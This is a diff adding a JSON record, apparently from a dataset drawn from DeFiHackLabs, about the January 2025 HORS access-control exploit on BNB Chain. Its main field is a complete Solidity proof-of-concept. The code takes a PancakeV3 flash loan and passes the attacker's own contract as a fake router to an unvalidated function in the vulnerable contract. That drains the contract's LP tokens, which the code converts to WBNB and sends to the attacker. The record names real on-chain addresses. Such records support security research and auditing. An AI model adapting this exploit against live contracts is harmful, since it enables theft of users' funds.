@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250108_hors",
+  "slug": "hors_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "HORS",
+  "attack_date": "2025-01-08",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "HORS - Access Control - Lost: 14.8 WBNB - Lost: 14.8 WBNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 14.8 WBNB\n// Attacker : https://bscscan.com/address/0x8Efb9311700439d70025d2B372fb54c61a60d5DF\n// Attack Contract : https://bscscan.com/address/0x75ff620FF0e63243e86b99510cDbaD1D5e76524E\n// Vulnerable Contract : https://bscscan.com/address/0x6f3390c6C200e9bE81b32110CE191a293dc0eaba\n// Attack Tx : https://bscscan.com/tx/0xc8572846ed313b12bf835e2748ff37dacf6b8ee1bab36972dc4ace5e9f25fed7\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x6f3390c6C200e9bE81b32110CE191a293dc0eaba#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1877032470098428058\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant HORS_ADDR = 0x1Bb30f2AD8Ff43BCD9964a97408B74f1BC6C8bc0;\naddress constant PANCAKE_V3_POOL = 0x172fcD41E0913e95784454622d1c3724f546f849;\naddress constant BSC_USD = 0x55d398326f99059fF775485246999027B3197955;\naddress constant WBNB_ADDR = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant CAKE_LP = 0xd5868B2e2B510A91964AbaFc2D683295586A8C70;\naddress constant PANCAKE_ROUTER = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\naddress constant VULN_CONTRACT = 0x6f3390c6C200e9bE81b32110CE191a293dc0eaba;\n\ncontract HORS is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 45587949 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = WBNB_ADDR;\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        AttackContract attackContract = new AttackContract();\n        attackContract.attack();\n    }\n}\n\n\ncontract AttackContract {\n    address public attacker;\n    constructor() {\n        attacker = msg.sender;\n    }\n    function attack() public {\n        bytes memory data = \"\";\n        IPancakeV3Pool(PANCAKE_V3_POOL).flash(address(this), 0, 0.1 ether, data);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) public {\n        // The VULN_CONTRACT contract, which holds the WBNB/HORS LP tokens, lacks proper input validation.\n        // attacker used a fake router contract (this) to drain the tokens.\n        bytes memory payload = abi.encodeWithSelector(\n            bytes4(0xf78283c7),\n            HORS_ADDR,\n            address(this),\n            CAKE_LP\n        );\n        (bool success, bytes memory returnData) = VULN_CONTRACT.call(payload);\n        require(success, string(returnData));\n\n        IERC20(CAKE_LP).approve(PANCAKE_ROUTER, type(uint256).max);\n        uint256 balance = IERC20(CAKE_LP).balanceOf(address(this));\n        IPancakeRouter(payable(PANCAKE_ROUTER)).removeLiquidity(WBNB_ADDR, HORS_ADDR, balance, 0, 0, address(this), block.timestamp);\n\n        IERC20(WBNB_ADDR).transfer(PANCAKE_V3_POOL, 0.1 ether + fee1);\n        IERC20(WBNB_ADDR).transfer(attacker, IERC20(WBNB_ADDR).balanceOf(address(this)));\n    }\n\n    function addLiquidity(\n        address tokenA,\n        address tokenB,\n        uint256 amountADesired,\n        uint256 amountBDesired,\n        uint256 amountAMin,\n        uint256 amountBMin,\n        address to,\n        uint256 deadline\n    ) public returns (uint256, uint256, uint256) {\n        uint256 horsBalance = IERC20(CAKE_LP).balanceOf(VULN_CONTRACT);\n        IERC20(CAKE_LP).transferFrom(VULN_CONTRACT, address(this), horsBalance);\n    }\n    \n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-01/HORS_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "14.8 WBNB"
+  }
+}
